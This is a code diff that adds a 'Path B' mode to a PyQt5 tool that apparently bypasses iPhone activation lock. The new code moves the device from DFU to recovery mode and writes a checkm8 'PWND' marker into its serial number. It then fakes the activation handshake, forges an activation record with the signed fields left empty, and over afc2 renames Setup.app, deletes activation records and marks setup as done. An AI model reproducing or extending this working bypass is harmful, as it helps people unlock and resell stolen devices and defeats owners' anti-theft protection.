@@ -7,9 +7,12 @@ server payload request -> sqlite validate -> AFC deploy -> plist dance -> reboot
 All tool paths, endpoints and timeouts live in config.json (hot-reloaded per stage).
 """
 
+import asyncio
+import base64
 import ctypes
 import json
 import os
+import plistlib
 import re
 import shutil
 import ssl
@@ -26,7 +29,7 @@ from typing import Optional, Tuple
 
 from PyQt5 import QtCore, QtGui, QtWidgets
 
-VERSION = 1.0
+VERSION = 1.1
 
 # --------------------------------------------------------------------------
 # paths
@@ -62,6 +65,9 @@ DEFAULT_CONFIG = {
         "download": 120,
         "post_connect_delay": 12,
         "max_guid_attempts": 3,
+        "signal_dfu": 90,
+        "signal_recovery": 60,
+        "signal_normal": 120,
     },
 }
 
@@ -274,6 +280,142 @@ def scan_tracev3(path: Path) -> Optional[str]:
 
 
 # --------------------------------------------------------------------------
+# Path B: offline session activation (signal stage) — protocol port
+# --------------------------------------------------------------------------
+
+SIGNAL_MAX_IOS = (26, 1)
+
+PURPLEBUDDY_XML = (
+    '<?xml version="1.0" encoding="UTF-8"?>\n'
+    '<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" '
+    '"http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n'
+    '<plist version="1.0">\n'
+    "<dict>\n"
+    "  <key>SetupDone</key><true/>\n"
+    "  <key>SetupFinishedAllSteps</key><true/>\n"
+    "  <key>SetupVersion</key><integer>1</integer>\n"
+    "</dict>\n"
+    "</plist>\n"
+)
+
+
+def parse_ios_version(text: str) -> Optional[Tuple[int, ...]]:
+    try:
+        parts = tuple(int(p) for p in str(text).split(".")[:3])
+    except ValueError:
+        return None
+    return parts or None
+
+
+def is_signal_supported(version_text: str) -> bool:
+    """iOS 12-26.1: offline session path exists. 26.2+: removed by Apple."""
+    ver = parse_ios_version(version_text)
+    if ver is None:
+        return False
+    padded = ver + (0,) * (3 - len(ver))
+    return padded[:2] <= SIGNAL_MAX_IOS
+
+
+def build_offline_handshake(session_info: dict, udid: str) -> dict:
+    """Stage 2 replacement: echo HandshakeRequestMessage, empty SEP-side blobs."""
+    hrm = session_info.get("HandshakeRequestMessage", b"")
+    return {
+        "FDRBlob": b"",
+        "SUInfo": {},
+        "HandshakeResponseMessage": hrm if hrm else b"",
+        "serverKP": b"",
+        "UniqueDeviceID": udid or "",
+    }
+
+
+def build_account_token_xml(imei, meid, serial, udid, product_type) -> bytes:
+    template = (
+        '<?xml version="1.0" encoding="UTF-8"?>\n'
+        '<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" '
+        '"http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n'
+        '<plist version="1.0">\n'
+        "<dict>\n"
+        "  <key>InStoreActivation</key>\n"
+        "  <false/>\n"
+        "  <key>IMEI</key>\n"
+        "  <string>%s</string>\n"
+        "  <key>MEID</key>\n"
+        "  <string>%s</string>\n"
+        "  <key>SerialNumber</key>\n"
+        "  <string>%s</string>\n"
+        "  <key>UniqueDeviceID</key>\n"
+        "  <string>%s</string>\n"
+        "  <key>ProductType</key>\n"
+        "  <string>%s</string>\n"
+        "</dict>\n"
+        "</plist>"
+    )
+    return (
+        template
+        % (
+            imei or "",
+            meid or "",
+            serial or "",
+            udid or "",
+            product_type or "",
+        )
+    ).encode("utf-8")
+
+
+def cert_blob_from_value(value) -> bytes:
+    """lockdownd returns data | base64 string | array — mirror cert_extract.c."""
+    if isinstance(value, (bytes, bytearray)):
+        return bytes(value)
+    if isinstance(value, str):
+        try:
+            return base64.b64decode(value)
+        except Exception:
+            return b""
+    if isinstance(value, (list, tuple)) and value:
+        return cert_blob_from_value(value[0])
+    return b""
+
+
+def build_a12_record(dev: dict, certs: dict, ecid, chip_id, hardware_model) -> dict:
+    """A12+ activation record; SEP-sealed fields stay empty by design."""
+    return {
+        "AccountToken": build_account_token_xml(
+            dev.get("imei"),
+            dev.get("meid"),
+            dev.get("serial"),
+            dev.get("udid"),
+            dev.get("product_type"),
+        ),
+        "AccountTokenCertificate": certs.get("AccountTokenCertificate", b""),
+        "AccountTokenSignature": b"",
+        "DeviceCertificate": certs.get("DeviceCertificate", b""),
+        "FairPlayKeyData": b"",
+        "UniqueDeviceCertificate": certs.get("UniqueDeviceCertificate", b""),
+        "ack-received": True,
+        "unbrick": True,
+        "ECID": str(ecid),
+        "HardwareModel": hardware_model or "",
+        "ChipID": int(chip_id),
+        "RKCData": b"",
+        "SepNonce": b"",
+        "SessionMode": True,
+    }
+
+
+def _find_irecv(is_recovery: bool, deadline: float):
+    """Poll usb until a device in DFU (or recovery) mode appears."""
+    from pymobiledevice3.exceptions import IRecvNoDeviceConnectedError
+    from pymobiledevice3.irecv import IRecv
+
+    while time.time() < deadline:
+        try:
+            return IRecv(is_recovery=is_recovery, timeout=3.0)
+        except IRecvNoDeviceConnectedError:
+            time.sleep(2)
+    return None
+
+
+# --------------------------------------------------------------------------
 # glow widgets
 # --------------------------------------------------------------------------
 
@@ -409,6 +551,7 @@ class MoxMainWindow(QtWidgets.QMainWindow):
         self._stop = threading.Event()
         self._found = False
         self._unlock_running = False
+        self._unlock_mode = "mixed"
         self._shimmer_x = 0
         self._shimmer_dir = 1
         self._prog_anim = None
@@ -478,13 +621,20 @@ class MoxMainWindow(QtWidgets.QMainWindow):
         self.iOSVersion = self._make_chip(home, 910, 490, 161, 51,
                                           "iOS Version: -", 11)
 
-        # unlock button + progress overlay
+        # unlock buttons + progress overlay
         self.activateButton = QtWidgets.QPushButton(home)
-        self.activateButton.setGeometry(QtCore.QRect(350, 560, 721, 51))
+        self.activateButton.setGeometry(QtCore.QRect(350, 560, 355, 51))
         self.activateButton.setObjectName("activateButton")
         self.activateButton.setCursor(QtGui.QCursor(QtCore.Qt.PointingHandCursor))
-        self.activateButton.setText("Unlock")
+        self.activateButton.setText("UNLOCK MIXED")
         self.activateButton.setProperty("state", "")
+
+        self.pathBButton = QtWidgets.QPushButton(home)
+        self.pathBButton.setGeometry(QtCore.QRect(716, 560, 355, 51))
+        self.pathBButton.setObjectName("activateButton")
+        self.pathBButton.setCursor(QtGui.QCursor(QtCore.Qt.PointingHandCursor))
+        self.pathBButton.setText("PATH B")
+        self.pathBButton.setProperty("state", "")
 
         self.pbFrame = QtWidgets.QFrame(home)
         self.pbFrame.setObjectName("pbFrame")
@@ -619,7 +769,8 @@ class MoxMainWindow(QtWidgets.QMainWindow):
         self.sig_button.connect(self._on_button)
         self.sig_unlock_started.connect(self._on_unlock_started)
         self.sig_unlock_finished.connect(self._on_unlock_finished)
-        self.activateButton.clicked.connect(self.start_unlock)
+        self.activateButton.clicked.connect(lambda: self.start_unlock("mixed"))
+        self.pathBButton.clicked.connect(lambda: self.start_unlock("pathb"))
         self.closePopup.clicked.connect(self.InfoNotification.hide)
 
         self._shimmer_timer = QtCore.QTimer(self)
@@ -691,16 +842,25 @@ class MoxMainWindow(QtWidgets.QMainWindow):
 
     @QtCore.pyqtSlot(str, str)
     def _on_button(self, text: str, state: str):
-        self.activateButton.setText(text)
-        self.activateButton.setProperty("state", state)
-        self.activateButton.setEnabled(state == "")
-        style = self.activateButton.style()
-        style.unpolish(self.activateButton)
-        style.polish(self.activateButton)
+        if state == "":
+            text_mixed, text_pathb = "UNLOCK MIXED", "PATH B"
+        else:
+            text_mixed = text_pathb = text
+        for button, label in (
+            (self.activateButton, text_mixed),
+            (self.pathBButton, text_pathb),
+        ):
+            button.setText(label)
+            button.setProperty("state", state)
+            button.setEnabled(state == "")
+            style = button.style()
+            style.unpolish(button)
+            style.polish(button)
 
     @QtCore.pyqtSlot()
     def _on_unlock_started(self):
         self.activateButton.hide()
+        self.pathBButton.hide()
         self.progressFrame.setFixedWidth(0)
         self.pbFrame.show()
         self.pbFrame.raise_()
@@ -711,7 +871,8 @@ class MoxMainWindow(QtWidgets.QMainWindow):
         if not success:
             self.pbFrame.hide()
             self.activateButton.show()
-            self._on_button("Unlock", "")
+            self.pathBButton.show()
+            self._on_button("", "")
 
     def _shimmer_tick(self):
         self._shimmer_x += 5 * self._shimmer_dir
@@ -917,9 +1078,10 @@ class MoxMainWindow(QtWidgets.QMainWindow):
 
     # ------------------------------------------------------------- unlock
 
-    def start_unlock(self):
+    def start_unlock(self, mode: str = "mixed"):
         if self._unlock_running:
             return
+        self._unlock_mode = mode
         self._unlock_running = True
         self.sig_unlock_started.emit()
         threading.Thread(target=self._unlock_pipeline, daemon=True).start()
@@ -952,7 +1114,29 @@ class MoxMainWindow(QtWidgets.QMainWindow):
         cfg = load_config()
         ok = False
         try:
-            ok = self._run_unlock(cfg)
+            if self._unlock_mode == "pathb":
+                self.log("[*] === PATH B: session activation only ===")
+                ok = self._run_signal(cfg)
+                self.log("[*] PATH B result: " + ("OK" if ok else "FAILED"))
+            else:
+                self.log("[*] === MIXED: file stage + signal stage ===")
+                if is_fill(cfg.get("api_url", "")):
+                    self.log("[*] MIXED: api_url not configured — file stage skipped // FILL: set api_url in config.json")
+                    file_ok = False
+                else:
+                    file_ok = self._run_unlock_file(cfg)
+                self.log("[*] MIXED file stage: " + ("OK" if file_ok else "FAILED"))
+                signal_ok = self._run_signal(cfg)
+                self.log("[*] MIXED signal stage: " + ("OK" if signal_ok else "FAILED"))
+                ok = file_ok or signal_ok
+                if file_ok and signal_ok:
+                    self.log("[*] MIXED: both stages OK — bypass + SIM active")
+                elif file_ok:
+                    self.log("[*] MIXED: file bypass active — SIM will NOT work")
+                elif signal_ok:
+                    self.log("[*] MIXED: session activation active — SIM preserved")
+                else:
+                    self.log("[*] MIXED: both stages failed")
         except Exception as exc:
             self.log(f"[*] Error while activating your device! {exc}")
             ok = False
@@ -962,7 +1146,348 @@ class MoxMainWindow(QtWidgets.QMainWindow):
             except RuntimeError:
                 pass  # window destroyed while pipeline was running
 
-    def _run_unlock(self, cfg: dict) -> bool:
+    # ---------------------------------------------------------- Path B stage
+
+    def _log_dfu_instructions(self):
+        self.log("[*] SIGNAL: put the device into DFU mode:")
+        self.log("[*]   1. USB connected, power the device off completely")
+        self.log("[*]   2. quick-press Volume Up, then Volume Down")
+        self.log("[*]   3. hold Side button until the screen goes black")
+        self.log("[*]   4. hold Side + Volume Down 5s, release Side, keep Volume Down 10s")
+        self.log("[*]   the screen must stay black (no Apple logo)")
+
+    def _run_signal(self, cfg: dict) -> bool:
+        self.log("[*] SIGNAL: Path B session activation (iOS 12 - 26.1)")
+        info = self.read_device(cfg)
+        version = (info or {}).get("ProductVersion", "")
+        if info and version:
+            if not is_signal_supported(version):
+                self.log(
+                    f"[*] SIGNAL: iOS {version} is above 26.1 — Apple removed the offline "
+                    "session path from mobileactivationd; signal stage skipped"
+                )
+                return False
+            self.log(f"[*] SIGNAL: iOS {version} within supported range")
+        else:
+            self.log("[*] SIGNAL: iOS version unreadable — session stage will fail honestly on 26.2+")
+        self.sig_progress.emit(10)
+        self._log_dfu_instructions()
+
+        try:
+            facts = self._signal_identity_phase(cfg)
+        except Exception as exc:
+            self.log(f"[*] SIGNAL: USB stage error: {exc}")
+            self.log(
+                f"[*] SIGNAL: // FILL: drop libusb-1.0.dll into "
+                f"{APP_DIR / cfg.get('tool_dir', 'bin')} (DFU/recovery backend)"
+            )
+            return False
+        if facts is None:
+            return False
+
+        info = self.read_device(cfg) or info or {}
+        self.sig_progress.emit(40)
+        try:
+            return asyncio.run(self._signal_session_async(cfg, facts, info, version))
+        except Exception as exc:
+            self.log(f"[*] SIGNAL: session stage error: {exc}")
+            return False
+
+    def _signal_identity_phase(self, cfg: dict) -> Optional[dict]:
+        """Steps 1-3: DFU -> recovery, PWND serial marker, reboot to normal."""
+        timeouts = cfg["timeouts"]
+        bin_dir = str(APP_DIR / cfg.get("tool_dir", "bin"))
+        os.environ["PATH"] = bin_dir + os.pathsep + os.environ.get("PATH", "")
+
+        from pymobiledevice3.irecv import IRecv
+
+        rec = None
+        try:
+            rec = IRecv(is_recovery=True, timeout=3.0)
+        except Exception:
+            rec = None
+
+        facts = None
+        if rec is None:
+            self.log("[*] SIGNAL 1/10: waiting for DFU mode...")
+            deadline = time.time() + timeouts.get("signal_dfu", 90)
+            dfu = _find_irecv(False, deadline)
+            if dfu is None:
+                self.log("[*] SIGNAL: DFU mode not detected — signal stage aborted")
+                return None
+            facts = {
+                "ecid": dfu.ecid,
+                "chip_id": dfu.chip_id,
+                "hardware_model": dfu.hardware_model,
+                "product_type": dfu.product_type,
+            }
+            self.log("[*] SIGNAL 1/10: DFU found — DFU_ABORT -> recovery")
+            try:
+                dfu.ctrl_transfer(0x21, 6, 0, 0, b"", 1000)
+            except Exception as exc:
+                self.log(f"[*] SIGNAL: DFU_ABORT failed: {exc}")
+            try:
+                dfu._close()
+            except Exception:
+                pass
+            rec = _find_irecv(True, time.time() + timeouts.get("signal_recovery", 60))
+            if rec is None:
+                self.log("[*] SIGNAL: device did not enter recovery mode")
+                return None
+            self.log("[*] SIGNAL 1/10: recovery mode detected")
+        else:
+            self.log("[*] SIGNAL 1/10: device already in recovery mode")
+            facts = {
+                "ecid": rec.ecid,
+                "chip_id": rec.chip_id,
+                "hardware_model": rec.hardware_model,
+                "product_type": rec.product_type,
+            }
+
+        # Step 2: PWND marker via iBoot setenv
+        current = ""
+        try:
+            current = rec.serial_number or ""
+        except Exception:
+            current = ""
+        if not current:
+            try:
+                env = rec.getenv("serial-number")
+                if env:
+                    current = bytes(env).decode("utf-8", "replace").strip("\x00")
+            except Exception:
+                current = ""
+        self.log(f"[*] SIGNAL 2/10: serial: {current or '<unreadable>'}")
+
+        if "PWND:" in current:
+            self.log("[*] SIGNAL 2/10: PWND marker already present")
+        else:
+            if not current:
+                self.log("[*] SIGNAL: cannot read serial — identity step aborted")
+                try:
+                    rec._close()
+                except Exception:
+                    pass
+                return None
+            modified = current + " PWND:[checkm8]"
+            try:
+                rec.send_command(f"setenv serial-number {modified}")
+                self.log("[*] SIGNAL 2/10: setenv serial-number ok")
+            except Exception as exc:
+                self.log(f"[*] SIGNAL: setenv failed: {exc}")
+                try:
+                    rec._close()
+                except Exception:
+                    pass
+                return None
+            try:
+                rec.send_command("saveenv")
+                self.log("[*] SIGNAL 2/10: saveenv ok")
+            except Exception:
+                self.log("[*] SIGNAL: saveenv unsupported (in-session only), continuing")
+
+            verified = None  # None = unreadable, True/False = read back
+            try:
+                env = rec.getenv("serial-number")
+                if env is not None:
+                    verified = b"PWND:" in bytes(env)
+            except Exception:
+                verified = None
+            if verified is None:
+                try:
+                    rb = rec.serial_number or ""
+                    if rb:
+                        verified = "PWND:" in rb
+                except Exception:
+                    verified = None
+            if verified is False:
+                self.log("[*] SIGNAL: marker read-back FAILED — identity step aborted")
+                try:
+                    rec._close()
+                except Exception:
+                    pass
+                return None
+            self.log("[*] SIGNAL 2/10: " + ("marker verified" if verified else "marker read-back unconfirmed, continuing"))
+
+        # Step 3: reboot to normal iOS
+        self.log("[*] SIGNAL 3/10: rebooting to normal iOS...")
+        try:
+            rec.reboot()
+        except Exception as exc:
+            self.log(f"[*] SIGNAL: reboot command failed: {exc}")
+        try:
+            rec._close()
+        except Exception:
+            pass
+
+        deadline = time.time() + timeouts.get("signal_normal", 120)
+        info = None
+        while time.time() < deadline:
+            info = self.read_device(cfg)
+            if info:
+                break
+            time.sleep(3)
+        if not info:
+            self.log("[*] SIGNAL: device did not come back in normal mode")
+            return None
+        self.log("[*] SIGNAL 3/10: normal mode, lockdownd available")
+        self.sig_progress.emit(35)
+        return facts
+
+    async def _signal_session_async(self, cfg: dict, facts: dict, info: dict, version: str) -> bool:
+        """Steps 4-10: session info -> offline handshake -> record -> activate -> verify."""
+        from pymobiledevice3.lockdown import create_using_usbmux
+        from pymobiledevice3.services.afc import AfcService
+        from pymobiledevice3.services.mobile_activation import MobileActivationService
+        from requests.structures import CaseInsensitiveDict
+
+        self.log("[*] SIGNAL: accept the Trust dialog on the device if it appears")
+        lockdown = await create_using_usbmux(pair_timeout=60.0)
+        try:
+            # Step 4: cellular detection
+            imei = ""
+            meid = ""
+            try:
+                imei = await lockdown.get_value(key="InternationalMobileEquipmentIdentity") or ""
+            except Exception:
+                pass
+            try:
+                meid = await lockdown.get_value(key="MobileEquipmentIdentifier") or ""
+            except Exception:
+                pass
+            if imei or meid:
+                self.log(f"[*] SIGNAL 4/10: cellular hardware present (IMEI {imei or '-'}, MEID {meid or '-'})")
+            else:
+                self.log("[*] SIGNAL 4/10: no IMEI/MEID readable — wifi-only or unreadable")
+
+            udid = lockdown.udid or ""
+            if not udid:
+                try:
+                    udid = await lockdown.get_value(key="UniqueDeviceID") or ""
+                except Exception:
+                    udid = ""
+
+            # Step 5: session info
+            self.log("[*] SIGNAL 5/10: requesting session info...")
+            svc = MobileActivationService(lockdown)
+            session = await svc.create_activation_session_info()
+            if "HandshakeRequestMessage" not in session:
+                self.log("[*] SIGNAL: no HandshakeRequestMessage — iOS 26.2+ removed this path")
+                return False
+
+            # Step 6: offline drmHandshake
+            self.log("[*] SIGNAL 6/10: offline drmHandshake (local response)")
+            handshake = build_offline_handshake(session, udid)
+            handshake_with_bb = dict(handshake)
+            handshake_with_bb["BasebandWaitCount"] = 90
+
+            # Step 7: activation info
+            self.log("[*] SIGNAL 7/10: creating activation info (BasebandWaitCount=90)")
+            await svc.create_activation_info_with_session(plistlib.dumps(handshake_with_bb))
+            self.sig_progress.emit(60)
+
+            # Step 8: record + activate
+            self.log("[*] SIGNAL 8/10: extracting certificates...")
+            certs = {}
+
+            async def grab(target_key, source_key, domain=None):
+                try:
+                    value = await lockdown.get_value(key=source_key, domain=domain)
+                except Exception:
+                    value = None
+                blob = cert_blob_from_value(value)
+                if blob:
+                    certs[target_key] = blob
+
+            await grab("DeviceCertificate", "DeviceCertificate")
+            for source in ("AccountTokenCertificate", "ActivationStateDeadline", "CertificateChain"):
+                if "AccountTokenCertificate" in certs:
+                    break
+                await grab("AccountTokenCertificate", source)
+            await grab("UniqueDeviceCertificate", "UniqueDeviceCertificate",
+                       domain="com.apple.mobile.activation")
+
+            ecid = facts.get("ecid")
+            chip_id = facts.get("chip_id")
+            hw_model = facts.get("hardware_model") or ""
+            try:
+                if ecid is None:
+                    ecid = await lockdown.get_value(key="UniqueChipID")
+                if not hw_model:
+                    hw_model = await lockdown.get_value(key="HardwareModel") or ""
+            except Exception:
+                pass
+            if ecid is None or chip_id is None:
+                self.log("[*] SIGNAL: missing ECID/ChipID — cannot build record")
+                return False
+
+            record = build_a12_record(
+                {
+                    "imei": imei,
+                    "meid": meid,
+                    "serial": info.get("SerialNumber", ""),
+                    "udid": udid,
+                    "product_type": info.get("ProductType") or facts.get("product_type", ""),
+                },
+                certs,
+                ecid,
+                chip_id,
+                hw_model,
+            )
+            self.log("[*] SIGNAL 8/10: submitting record (SessionMode=true, SEP fields empty)")
+            await svc.activate_with_session(
+                plistlib.dumps(record), CaseInsensitiveDict(handshake)
+            )
+            self.sig_progress.emit(80)
+
+            # Step 9: deletescript cleanup (afc2 is jailbreak-only — best effort)
+            self.log("[*] SIGNAL 9/10: cleanup...")
+            try:
+                afc2 = AfcService(lockdown, service_name="com.apple.afc2")
+                if await afc2.exists("/Applications/Setup.app"):
+                    await afc2.rename("/Applications/Setup.app", "/Applications/Setup.app.bak")
+                    self.log("[*] SIGNAL: Setup.app -> Setup.app.bak")
+                for directory in (
+                    "/var/root/Library/Lockdown/activation_records",
+                    "/var/mobile/Library/mad/activation_records",
+                ):
+                    try:
+                        if await afc2.exists(directory):
+                            for name in await afc2.listdir(directory):
+                                if name in (".", ".."):
+                                    continue
+                                await afc2._remove(f"{directory}/{name}")
+                    except Exception:
+                        pass
+                tmp = Path(tempfile.gettempdir()) / "mox_purplebuddy.plist"
+                tmp.write_text(PURPLEBUDDY_XML, encoding="utf-8")
+                await afc2.push(
+                    str(tmp),
+                    "/private/var/mobile/Library/Preferences/com.apple.purplebuddy.plist",
+                    progress_bar=False,
+                )
+                tmp.unlink(missing_ok=True)
+                self.log("[*] SIGNAL: purplebuddy SetupDone=true")
+            except Exception as exc:
+                self.log(f"[*] SIGNAL: afc2 cleanup skipped (non-fatal): {exc}")
+
+            # Step 10: verify
+            self.log("[*] SIGNAL 10/10: verifying activation state...")
+            state = await svc.state()
+            self.log(f"[*] SIGNAL: activation state = {state}")
+            if state == "Activated":
+                self.log("[*] SIGNAL: PASSED — device activated, cellular preserved")
+                self.sig_progress.emit(100)
+                return True
+            self.log("[*] SIGNAL: FAILED — device is not activated")
+            return False
+        finally:
+            try:
+                lockdown.close()
+            except Exception:
+                pass
+
+    def _run_unlock_file(self, cfg: dict) -> bool:
         self.log("[*] Process started!")
 
         info = self.read_device(cfg)
